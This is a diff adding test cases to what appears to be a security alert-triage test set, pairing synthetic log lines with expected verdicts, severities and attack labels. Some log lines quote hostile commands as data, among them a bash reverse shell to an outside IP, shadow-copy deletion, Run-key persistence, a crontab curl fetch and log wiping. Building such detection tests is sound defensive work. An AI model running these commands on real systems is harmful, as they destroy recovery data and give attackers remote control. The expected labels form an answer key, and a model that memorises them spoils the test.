@@ -990,6 +990,2814 @@
           "c2"
         ]
       }
+    },
+    {
+      "id": "t2-ssh-max-tries",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX1 sshd[812]: error: maximum authentication attempts exceeded for root from 203.0.113.20 port 50122 ssh2"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "brute-force"
+        ]
+      }
+    },
+    {
+      "id": "t2-spray-many-accounts",
+      "log": [
+        "2026-12-24 09:00:00 DC01 alert: many accounts failed to sign in from 203.0.113.21 within 5 minutes"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "t2-entra-unfamiliar",
+      "log": [
+        "2026-12-24 09:00:00 Entra ID risk event unfamiliar sign-in properties user=somchai src=198.51.100.31"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "impossible-travel"
+        ]
+      }
+    },
+    {
+      "id": "t2-mfa-declined",
+      "log": [
+        "2026-12-24 09:00:00 Entra ID user declined the authentication request user=somchai count=14"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mfa-fatigue"
+        ]
+      }
+    },
+    {
+      "id": "t2-m365-phish-delivered",
+      "log": [
+        "2026-12-24 09:00:00 Defender for Office verdict=Phish sender=billing@example.net recipient=somchai action=delivered"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "t2-office-spawns-shell",
+      "log": [
+        "2026-12-24 09:00:00 PC-14 EDR process parent=winword.exe child=powershell.exe user=somchai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "t2-files-renamed-locked",
+      "log": [
+        "2026-12-24 09:00:00 FS01 4120 files renamed to *.locked by user=svc_backup"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "t2-wmi-shadow-delete",
+      "log": [
+        "2026-12-24 09:00:00 PC-14 cmd=\"Get-WmiObject Win32_Shadowcopy | ForEach-Object { $_.Delete() }\" event=Win32_Shadowcopy delete"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "t2-ids-horizontal-scan",
+      "log": [
+        "2026-12-24 09:00:00 IDS horizontal scan from 10.1.4.9 to 254 hosts port 445"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "t2-waf-schema-probe",
+      "log": [
+        "2026-12-24 09:00:00 WAF alert uri=/item?id=1 match=\"select table_name from information_schema.tables\" src=203.0.113.24 action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "sql-injection"
+        ]
+      }
+    },
+    {
+      "id": "t2-encoded-traversal",
+      "log": [
+        "2026-12-24 09:00:00 WEB01 GET /download?f=..%2f..%2fconfig src=203.0.113.25 status=403"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "web-exploit"
+        ]
+      }
+    },
+    {
+      "id": "t2-nginx-spawns-sh",
+      "log": [
+        "2026-12-24 09:00:00 WEB02 EDR process parent=nginx child=/bin/sh user=www-data"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "web-shell"
+        ]
+      }
+    },
+    {
+      "id": "t2-bash-dev-tcp",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 auditd cmd=\"bash -i >& /dev/tcp/198.51.100.40/443\" user=www-data"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "c2"
+        ]
+      }
+    },
+    {
+      "id": "t2-dns-high-entropy",
+      "log": [
+        "2026-12-24 09:00:00 NDR high entropy subdomains in dns queries from 10.1.5.9 to example.net"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dns-tunnel"
+        ]
+      }
+    },
+    {
+      "id": "t2-amsi-bypass",
+      "log": [
+        "2026-12-24 09:00:00 PC-15 EDR amsi bypass detected process=powershell.exe user=anan"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "powershell"
+        ]
+      }
+    },
+    {
+      "id": "t2-ntds-copied",
+      "log": [
+        "2026-12-24 09:00:00 DC01 file copy path=C:\\Windows\\NTDS\\ntds.dit user=adm_temp"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "credential-dump"
+        ]
+      }
+    },
+    {
+      "id": "t2-pth",
+      "log": [
+        "2026-12-24 09:00:00 NDR pass-the-hash suspected src=10.1.4.9 dst=10.1.4.20"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "lateral-movement"
+        ]
+      }
+    },
+    {
+      "id": "t2-upload-to-mega",
+      "log": [
+        "2026-12-24 09:00:00 PROXY user=anan uploaded 18 GB to mega.nz"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "t2-sudo-group",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 cmd=\"usermod -aG sudo deploy2\" user=root"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "t2-aws-admin-policy",
+      "log": [
+        "2026-12-24 09:00:00 CloudTrail eventName=AttachUserPolicy policy=AdministratorAccess user=temp-dev"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "t2-run-key",
+      "log": [
+        "2026-12-24 09:00:00 PC-15 cmd=\"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d c:\\t\\u.exe\""
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence"
+        ]
+      }
+    },
+    {
+      "id": "t2-cloudtrail-stopped",
+      "log": [
+        "2026-12-24 09:00:00 CloudTrail eventName=StopLogging user=temp-dev src=198.51.100.44"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "t2-bash-history-cleared",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 cmd=\"history -c\" user=deploy2"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "log-cleared"
+        ]
+      }
+    },
+    {
+      "id": "t2-ddos-volumetric",
+      "log": [
+        "2026-12-24 09:00:00 EDGE volumetric attack 40 Gbps dst=203.0.113.80 action=mitigated"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ddos"
+        ]
+      }
+    },
+    {
+      "id": "t2-asrep",
+      "log": [
+        "2026-12-24 09:00:00 NDR as-rep roasting suspected src=10.1.4.9"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "kerberoasting"
+        ]
+      }
+    },
+    {
+      "id": "t2-replication-from-pc",
+      "log": [
+        "2026-12-24 09:00:00 NDR drsuapi replication request from workstation 10.1.4.9 to DC01"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dcsync"
+        ]
+      }
+    },
+    {
+      "id": "t2-minerd",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX3 process=minerd cpu=99 user=www-data"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Medium",
+        "scenarios": [
+          "cryptomining"
+        ]
+      }
+    },
+    {
+      "id": "t2-rule-hides-mail",
+      "log": [
+        "2026-12-24 09:00:00 M365 inbox rule created user=somchai action=DeleteMessage subject contains invoice"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mail-forwarding"
+        ]
+      }
+    },
+    {
+      "id": "t2-wmic-remote-process",
+      "log": [
+        "2026-12-24 09:00:00 PC-15 cmd=\"wmic /node:10.1.4.20 process call create calc.exe\""
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "lolbin"
+        ]
+      }
+    },
+    {
+      "id": "t2-token-reused",
+      "log": [
+        "2026-12-24 09:00:00 IdP refresh token reuse detected user=somchai src=198.51.100.47"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "token-theft"
+        ]
+      }
+    },
+    {
+      "id": "t2-normal-01",
+      "log": [
+        "2026-12-24 09:00:00 HELPDESK user=somchai asked to add a second phone for MFA"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-02",
+      "log": [
+        "2026-12-24 09:00:00 GIT commit message: rename locked door form"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-03",
+      "log": [
+        "2026-12-24 09:00:00 BACKUP job finished 4120 files copied to FS02"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-04",
+      "log": [
+        "2026-12-24 09:00:00 INTRANET article published: how to report a suspicious email"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-05",
+      "log": [
+        "2026-12-24 09:00:00 DBA maintenance window: rebuild index on table orders"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-06",
+      "log": [
+        "2026-12-24 09:00:00 CloudTrail eventName=StartLogging user=cloud-team"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-07",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 logrotate: compressed /var/log/syslog.1"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-08",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 cron: crontab reloaded"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-09",
+      "log": [
+        "2026-12-24 09:00:00 IdP refresh token issued user=somchai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-10",
+      "log": [
+        "2026-12-24 09:00:00 EDGE traffic report: normal volume 2 Gbps"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-11",
+      "log": [
+        "2026-12-24 09:00:00 PC-15 winword.exe opened report.docx user=anan"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-12",
+      "log": [
+        "2026-12-24 09:00:00 DNS server restarted after update"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-13",
+      "log": [
+        "2026-12-24 09:00:00 PROXY user=anan uploaded 20 MB to intranet.example.com"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-14",
+      "log": [
+        "2026-12-24 09:00:00 AWS user=cloud-team listed policies"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-15",
+      "log": [
+        "2026-12-24 09:00:00 Awareness training: phish alert button lesson completed by 40 staff"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-16",
+      "log": [
+        "2026-12-24 09:00:00 SRV-LNX2 logrotate: rm /var/log/app.log.7.gz"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-17",
+      "log": [
+        "2026-12-24 09:00:00 CI job cmd=\"rm -rf /tmp/build\" user=runner"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-18",
+      "log": [
+        "2026-12-24 09:00:00 EDR scan finished: no malicious file found on PC-15"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-19",
+      "log": [
+        "2026-12-24 09:00:00 C&C Trading invoice 1042 received"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-20",
+      "log": [
+        "2026-12-24 09:00:00 ADMIN cmd=\"Get-MpPreference\" user=itops"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-21",
+      "log": [
+        "2026-12-24 09:00:00 GIT readme updated: how to decrypt backups with the company key"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-22",
+      "log": [
+        "2026-12-24 09:00:00 CI cmd=\"docker run httpd /bin/sh -c ls\" user=runner"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-23",
+      "log": [
+        "2026-12-24 09:00:00 WEB01 GET /docs/information_schema-guide.html status=200"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-24",
+      "log": [
+        "2026-12-24 09:00:00 FS01 user=anan renamed report.docx to report-locked.docx"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-25",
+      "log": [
+        "2026-12-24 09:00:00 MAIL autoforward disabled for all users by admin"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-26",
+      "log": [
+        "2026-12-24 09:00:00 IDS signatures updated: amplification attack rules added"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "t2-normal-27",
+      "log": [
+        "2026-12-24 09:00:00 ADMIN reviewed fail2ban ban list"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-credential-stuffing",
+      "log": [
+        "2026-12-24 10:00:00 IDP credential stuffing suspected 900 attempts from 203.0.113.30 on login page"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "credential-stuffing"
+        ]
+      }
+    },
+    {
+      "id": "b3-web-scan",
+      "log": [
+        "2026-12-24 10:00:00 WAF user-agent=nikto src=203.0.113.31 requests=2400 action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "web-scan"
+        ]
+      }
+    },
+    {
+      "id": "b3-ad-recon",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR process=sharphound.exe user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ad-recon"
+        ]
+      }
+    },
+    {
+      "id": "b3-privilege-escalation",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR uac bypass detected user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "privilege-escalation"
+        ]
+      }
+    },
+    {
+      "id": "b3-process-injection",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR createremotethread into explorer.exe by u.exe user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "process-injection"
+        ]
+      }
+    },
+    {
+      "id": "b3-dll-sideloading",
+      "log": [
+        "2026-12-24 10:00:00 PC-22 EDR unsigned dll loaded by signed updater.exe user=nida"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dll-sideloading"
+        ]
+      }
+    },
+    {
+      "id": "b3-forged-ticket",
+      "log": [
+        "2026-12-24 10:00:00 DC01 NDR golden ticket suspected user=wichai"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "forged-ticket"
+        ]
+      }
+    },
+    {
+      "id": "b3-adcs-abuse",
+      "log": [
+        "2026-12-24 10:00:00 CA01 certificate requested on behalf of administrator by user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "adcs-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-ntlm-relay",
+      "log": [
+        "2026-12-24 10:00:00 NDR llmnr poisoning from 10.1.7.7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ntlm-relay"
+        ]
+      }
+    },
+    {
+      "id": "b3-arp-spoofing",
+      "log": [
+        "2026-12-24 10:00:00 SW-CORE1 gateway mac changed for 10.1.7.1 on port 14"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "arp-spoofing"
+        ]
+      }
+    },
+    {
+      "id": "b3-rogue-wifi",
+      "log": [
+        "2026-12-24 10:00:00 WLC evil twin of corporate ssid seen near floor 3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "rogue-wifi"
+        ]
+      }
+    },
+    {
+      "id": "b3-container-escape",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N2 docker.sock mounted in container web-7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "container-escape"
+        ]
+      }
+    },
+    {
+      "id": "b3-k8s-abuse",
+      "log": [
+        "2026-12-24 10:00:00 K8S audit clusterrolebinding created cluster-admin for serviceaccount web"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "k8s-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-cloud-credentials",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail instance role web-role used from outside AWS src=198.51.100.60"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-credentials"
+        ]
+      }
+    },
+    {
+      "id": "b3-cloud-exposure",
+      "log": [
+        "2026-12-24 10:00:00 CSPM bucket hr-files is publicly accessible"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-exposure"
+        ]
+      }
+    },
+    {
+      "id": "b3-supply-chain",
+      "log": [
+        "2026-12-24 10:00:00 CI malicious package found in lockfile build=812"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "supply-chain"
+        ]
+      }
+    },
+    {
+      "id": "b3-xss",
+      "log": [
+        "2026-12-24 10:00:00 WAF cross-site scripting src=203.0.113.33 uri=/search action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "xss"
+        ]
+      }
+    },
+    {
+      "id": "b3-api-abuse",
+      "log": [
+        "2026-12-24 10:00:00 API gateway idor pattern user=client77 read 4100 customer records"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "api-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-remote-tool",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 EDR anydesk unapproved install user=malee"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "remote-tool"
+        ]
+      }
+    },
+    {
+      "id": "b3-usb-threat",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 EDR autorun.inf on removable drive user=malee"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "usb-threat"
+        ]
+      }
+    },
+    {
+      "id": "b3-insider-collection",
+      "log": [
+        "2026-12-24 10:00:00 DLP mass download 6200 files user=krit"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "b3-click-to-run",
+      "log": [
+        "2026-12-24 10:00:00 PC-24 EDR runmru powershell command pasted user=pim"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "click-to-run"
+        ]
+      }
+    },
+    {
+      "id": "b3-voice-phishing",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK caller impersonated finance director and asked for a password reset"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "voice-phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-decoy-touched",
+      "log": [
+        "2026-12-24 10:00:00 DC01 decoy account svc_vault used from 10.1.7.7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "decoy-touched"
+        ]
+      }
+    },
+    {
+      "id": "b3-ot-command",
+      "log": [
+        "2026-12-24 10:00:00 OT-GW1 modbus unauthorized write to PLC-3 from 10.1.8.4"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ot-command"
+        ]
+      }
+    },
+    {
+      "id": "b3-exposed-service",
+      "log": [
+        "2026-12-24 10:00:00 SCAN rdp on SRV-OLD1 exposed to internet"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exposed-service"
+        ]
+      }
+    },
+    {
+      "id": "b3-normal-01",
+      "log": [
+        "2026-12-24 10:00:00 HR user=krit downloaded the leave form"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-02",
+      "log": [
+        "2026-12-24 10:00:00 CI build=813 dependencies installed, no findings"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-03",
+      "log": [
+        "2026-12-24 10:00:00 WLC new approved access point added on floor 3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-04",
+      "log": [
+        "2026-12-24 10:00:00 SW-CORE1 port 14 up"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-05",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N2 container web-8 started"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-06",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail role web-role assumed by instance i-1"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-07",
+      "log": [
+        "2026-12-24 10:00:00 CSPM bucket hr-files private, encryption on"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-08",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 anydesk approved by IT ticket 5521 closed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-09",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK caller verified by call back, password reset done"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-10",
+      "log": [
+        "2026-12-24 10:00:00 OT-GW1 modbus read PLC-3 by historian"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-11",
+      "log": [
+        "2026-12-24 10:00:00 CA01 certificate renewed for web server"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-12",
+      "log": [
+        "2026-12-24 10:00:00 API gateway user=client77 read own profile"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-13",
+      "log": [
+        "2026-12-24 10:00:00 PC-22 signed dll loaded by updater.exe"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-14",
+      "log": [
+        "2026-12-24 10:00:00 SCAN rdp on SRV-OLD1 closed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-15",
+      "log": [
+        "2026-12-24 10:00:00 LAB red team report meeting at 10:00"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-16",
+      "log": [
+        "2026-12-24 10:00:00 USB keyboard connected PC-24"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-chain-phish-to-ransom",
+      "log": [
+        "2026-12-24 10:00:00 PC-31 mail phishing link opened user=dao",
+        "2026-12-24 10:01:00 PC-31 powershell.exe -enc SQBFAFgA user=dao",
+        "2026-12-24 10:02:00 PC-31 schtasks /create /tn upd user=dao",
+        "2026-12-24 10:03:00 PC-31 lsass dump by procdump user=dao",
+        "2026-12-24 10:04:00 FS01 4100 files renamed to *.locked user=dao"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware",
+          "credential-dump",
+          "powershell",
+          "persistence",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-clickfix-infostealer",
+      "log": [
+        "2026-12-24 10:00:00 PC-32 fake captcha page opened user=fon",
+        "2026-12-24 10:01:00 PC-32 runmru powershell command user=fon",
+        "2026-12-24 10:02:00 PC-32 beacon to 198.51.100.71 every 60s user=fon",
+        "2026-12-24 10:03:00 M365 inbox rule deletemessage created user=fon",
+        "2026-12-24 10:04:00 PROXY user=fon uploaded 4 GB to mega.nz"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "exfiltration",
+          "c2",
+          "mail-forwarding",
+          "click-to-run"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-web-to-host",
+      "log": [
+        "2026-12-24 10:00:00 WEB05 exploit attempt cve-2026-0001 src=198.51.100.72",
+        "2026-12-24 10:01:00 WEB05 process parent=nginx child=/bin/sh",
+        "2026-12-24 10:02:00 WEB05 crontab added curl http://example.net/x",
+        "2026-12-24 10:03:00 WEB05 rm -rf /var/log",
+        "2026-12-24 10:04:00 WEB05 secretsdump output found"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "web-shell",
+          "credential-dump",
+          "web-exploit",
+          "persistence",
+          "log-cleared"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-ad-takeover",
+      "log": [
+        "2026-12-24 10:00:00 PC-33 sharphound.exe user=yut",
+        "2026-12-24 10:01:00 PC-33 uac bypass detected user=yut",
+        "2026-12-24 10:02:00 DC01 as-rep roasting suspected user=yut",
+        "2026-12-24 10:03:00 PC-33 defender real-time protection disabled user=yut",
+        "2026-12-24 10:04:00 DC01 dcsync suspected user=yut"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "dcsync",
+          "defense-disabled",
+          "kerberoasting",
+          "ad-recon",
+          "privilege-escalation"
+        ]
